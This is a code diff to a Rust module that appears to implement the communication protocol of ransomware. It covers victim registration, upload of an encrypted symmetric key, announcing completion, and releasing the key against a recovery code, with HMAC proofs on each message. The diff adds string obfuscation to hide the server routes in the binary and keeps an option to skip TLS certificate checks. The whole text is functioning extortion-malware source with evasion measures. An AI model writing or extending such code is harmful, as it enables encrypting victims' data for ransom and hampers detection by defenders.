@@ -34,11 +34,6 @@ pub mod types {
                 pub const fn as_bytes(&self) -> &[u8] {
                     self.0.as_bytes()
                 }
-
-                #[must_use]
-                pub fn into_string(self) -> String {
-                    self.0
-                }
             }
 
             impl std::fmt::Display for $name {
@@ -101,6 +96,34 @@ pub mod structs {
         pub code: RecoveryCode,
         pub proof: Proof,
     }
+
+    impl Registration {
+        #[must_use]
+        pub const fn proof_parts<'a>(id: &'a VictimId, hostname: &'a str) -> [&'a [u8]; 3] {
+            [b"register", id.as_bytes(), hostname.as_bytes()]
+        }
+    }
+
+    impl UploadSymKey {
+        #[must_use]
+        pub const fn proof_parts<'a>(id: &'a VictimId, key: &'a EncryptedSymKey) -> [&'a [u8]; 3] {
+            [b"upload-sym-key", id.as_bytes(), key.as_bytes()]
+        }
+    }
+
+    impl AnnounceCompletion {
+        #[must_use]
+        pub const fn proof_parts(id: &VictimId) -> [&[u8]; 3] {
+            [b"announce-completion", id.as_bytes(), &[]]
+        }
+    }
+
+    impl DownloadSymKey {
+        #[must_use]
+        pub const fn proof_parts<'a>(id: &'a VictimId, code: &'a RecoveryCode) -> [&'a [u8]; 3] {
+            [b"download-sym-key", id.as_bytes(), code.as_bytes()]
+        }
+    }
 }
 
 pub mod responses {
@@ -131,37 +154,48 @@ pub mod codes {
 pub mod routes {
     use std::sync::LazyLock;
 
-    pub static REGISTER: LazyLock<String> = LazyLock::new(|| lc!("/register"));
-    pub static UPLOAD_SYM_KEY: LazyLock<String> = LazyLock::new(|| lc!("/upload-sym-key"));
+    use obfstr::obfstring;
+
+    pub static REGISTER: LazyLock<String> = LazyLock::new(|| obfstring!("/register"));
+    pub static UPLOAD_SYM_KEY: LazyLock<String> = LazyLock::new(|| obfstring!("/upload-sym-key"));
     pub static ANNOUNCE_COMPLETION: LazyLock<String> =
-        LazyLock::new(|| lc!("/announce-completion"));
-    pub static DOWNLOAD_SYM_KEY: LazyLock<String> = LazyLock::new(|| lc!("/download-sym-key"));
-    pub static DOWNLOAD_DIR: LazyLock<String> = LazyLock::new(|| lc!("/download"));
+        LazyLock::new(|| obfstring!("/announce-completion"));
+    pub static DOWNLOAD_SYM_KEY: LazyLock<String> =
+        LazyLock::new(|| obfstring!("/download-sym-key"));
+    pub static DOWNLOAD_DIR: LazyLock<String> = LazyLock::new(|| obfstring!("/download"));
     pub static ASYM_PUB_KEY_PATH: LazyLock<String> =
-        LazyLock::new(|| lc!("/download/asym-pub-key.pem"));
+        LazyLock::new(|| obfstring!("/download/asym-pub-key.pem"));
 }
 
 pub mod client {
-    use std::{sync::LazyLock, time::Duration};
+    use std::{
+        sync::{Arc, LazyLock},
+        time::Duration,
+    };
 
     use serde::Serialize;
     use tracing::debug;
     use ureq::{
         Agent,
-        tls::{Certificate, RootCerts, TlsConfig},
+        tls::{Certificate, RootCerts, TlsConfig, TlsConfigBuilder},
     };
 
     use crate::{
         error::Error,
+        tls,
         web::{
             client_tls::ca_certificate,
             ureq_client::{web_get_recv_bytes_ureq, web_post_send_json_recv_text_ureq},
         },
     };
 
-    fn agent_from_config(tls_config: TlsConfig) -> Agent {
+    fn agent_from_config(tls_config: TlsConfigBuilder) -> Agent {
         Agent::config_builder()
-            .tls_config(tls_config)
+            .tls_config(
+                tls_config
+                    .unversioned_rustls_crypto_provider(Arc::new(tls::provider()))
+                    .build(),
+            )
             .timeout_global(Some(Duration::from_secs(30)))
             .timeout_connect(Some(Duration::from_secs(10)))
             .build()
@@ -170,17 +204,16 @@ pub mod client {
 
     fn create_agent_without_verification() -> Agent {
         debug!("Creating web client without server certificate verification");
-        agent_from_config(TlsConfig::builder().disable_verification(true).build())
+        agent_from_config(TlsConfig::builder().disable_verification(true))
     }
 
     fn create_agent_with_verification() -> Result<Agent, &'static str> {
         debug!("Creating web client with server certificate verification");
         let ca_bytes = ca_certificate().map_err(|_| "ca-cert.pem")?;
         let ca_cert = Certificate::from_pem(&ca_bytes).map_err(|_| "ca-cert.pem")?;
-        let tls_config = TlsConfig::builder()
-            .root_certs(RootCerts::new_with_certs(&[ca_cert]))
-            .build();
-        Ok(agent_from_config(tls_config))
+        Ok(agent_from_config(
+            TlsConfig::builder().root_certs(RootCerts::new_with_certs(&[ca_cert])),
+        ))
     }
 
     static AGENT_VERIFY: LazyLock<Result<Agent, &'static str>> =
@@ -261,8 +294,8 @@ pub mod validate {
     use std::sync::LazyLock;
 
     use hex::{decode, encode};
-    use purecrypto::hash::HmacSha256;
     use regex::Regex;
+    use rind::{constant_time, hmac};
 
     use super::types::Proof;
 
@@ -313,8 +346,16 @@ pub mod validate {
     }
 
     #[must_use]
-    pub fn create_proof(proof_source: &[u8], secret: &str) -> Proof {
-        let tag = HmacSha256::mac(secret.as_bytes(), proof_source);
+    pub fn create_proof_parts<'a>(
+        parts: impl IntoIterator<Item = &'a [u8]>,
+        secret: &str,
+    ) -> Proof {
+        let key = hmac::Key::new(&hmac::HMAC_SHA256, secret.as_bytes());
+        let mut context = hmac::Context::with_key(&key);
+        for part in parts {
+            context.update(part);
+        }
+        let tag = context.sign();
         Proof::new(encode(tag.as_ref()))
     }
 
@@ -325,15 +366,21 @@ pub mod validate {
     }
 
     #[must_use]
-    pub fn check_proof(proof_source: &[u8], secret: &str, proof: &str) -> bool {
+    pub fn check_proof_parts<'a>(
+        parts: impl IntoIterator<Item = &'a [u8]>,
+        secret: &str,
+        proof: &str,
+    ) -> bool {
         let Ok(expected) = decode(proof) else {
             return false;
         };
-        bool::from(
-            HmacSha256::new(secret.as_bytes())
-                .chain(proof_source)
-                .verify(&expected),
-        )
+        let key = hmac::Key::new(&hmac::HMAC_SHA256, secret.as_bytes());
+        let mut context = hmac::Context::with_key(&key);
+        for part in parts {
+            context.update(part);
+        }
+        let tag = context.sign();
+        constant_time::verify(tag.as_ref(), &expected).is_ok()
     }
 }
 
